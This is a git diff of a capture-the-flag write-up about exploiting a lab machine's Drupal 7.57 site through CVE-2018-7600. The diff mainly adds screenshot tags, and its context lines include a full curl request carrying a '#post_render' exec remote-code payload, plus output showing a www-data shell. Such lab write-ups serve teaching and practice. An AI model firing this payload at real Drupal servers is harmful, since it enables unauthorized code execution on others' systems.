@@ -101,6 +101,10 @@ Four things stand out:
 - `55913` is `rpc.statd` (RPC #100024), exposed because `rpcbind` listens. The port is dynamic and only shows up through `rpcinfo`.
 - The page title still says `192.168.226.134`, the address the image was built on. That mismatch belongs to the machine, not a redirect.
 
+Port 80 serves the Drupal site:
+
+<img src="chinese-web.png" alt="Drupal site served on port 80 at 192.168.1.7" width="100%">
+
 ## 3. Drupal 7.57 to RCE
 
 `/CHANGELOG.txt` names the exact release:
@@ -120,6 +124,8 @@ Drupal 7.56, 2017-06-21
 Drupal 7.55, 2017-06-07
 ```
 
+<img src="changelog.png" alt="Drupal 7.57 shown in CHANGELOG.txt" width="100%">
+
 The fix for CVE-2018-7600 landed in 7.58, so 7.57 is the last vulnerable release of the 7 line.
 
 The request most public PoCs send (`element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax`) is the Drupal 8 path. Against this box it just returns the register form:
@@ -129,9 +135,9 @@ The request most public PoCs send (`element_parents=account/mail/%23value&ajax_f
 └─$ curl -s -X POST "http://192.168.1.7/?q=user/register&element_parents=account%2Fmail%2F%23value&ajax_form=1&_wrapper_format=drupal_ajax" \
   --data "form_id=user_register_form&_drupal_ajax=1&mail[#post_render][]=exec&mail[#type]=markup&mail[#markup]=id" -o /dev/null -w "%{http_code} %{size_download}\n"
 200 8466
-
-(8466 bytes of HTML, no command output)
 ```
+
+Both numbers come from `-w`: HTTP 200 and 8466 bytes of HTML, with no command output.
 
 Drupal 7 needs two requests. The first one seeds the `user_pass` form with a render array that carries `#post_render`. The second asks the file AJAX endpoint to render the `name/#value` subtree, which fires the callback.
 
@@ -201,6 +207,8 @@ uid=33(www-data) gid=33(www-data) groups=33(www-data)
 chinese
 ```
 
+<img src="webshell-http.png" alt="Webshell running id as www-data over HTTP" width="100%">
+
 The web folder also carries the machine's own hint:
 
 ```bash
@@ -213,7 +221,11 @@ The web folder also carries the machine's own hint:
 3. Once you gain web access, look for path to root.
 ```
 
+<img src="hint-web.png" alt="hint.txt in the web root with the intended path" width="100%">
+
 That is the intended route: brute force the login, install a module from an archive, get PHP execution. The CVE reaches the same `www-data` shell in two requests, so the login step never happens.
+
+<img src="login-web.png" alt="Drupal login page the hint points at" width="100%">
 
 The user flag sits next to the web root:
 
